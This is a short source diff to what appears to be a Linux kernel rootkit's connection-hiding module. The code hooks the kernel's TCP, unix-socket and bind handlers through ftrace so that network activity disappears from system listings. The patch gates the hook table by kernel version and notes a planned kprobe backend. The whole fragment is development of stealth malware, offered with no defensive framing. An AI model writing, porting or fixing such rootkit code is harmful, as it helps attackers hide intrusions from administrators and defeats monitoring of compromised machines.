@@ -597,6 +597,7 @@ static notrace asmlinkage long hooked_unix_seq_show(struct seq_file *seq, void *
     return orig_unix_seq_show(seq, v);
 }
 
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
     HOOK("tcp4_seq_show", hooked_tcp4_seq_show, &orig_tcp4_seq_show),
     HOOK("tcp6_seq_show", hooked_tcp6_seq_show, &orig_tcp6_seq_show),
@@ -608,6 +609,12 @@ static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_bind", hooked_inet_bind, &orig_inet_bind),
     HOOK("unix_seq_show", hooked_unix_seq_show, &orig_unix_seq_show),
 };
+#else
+/* <4.17: bodies are ftrace-style — registered but inert would crash
+ * (NULL RIP, serial-verified). Gated empty until per-hook conversion
+ * (P6). See docs/KPROBE_BACKEND.md. */
+static struct ftrace_hook hooks[0];
+#endif
 
 notrace int hiding_tcp_init(void)
 {
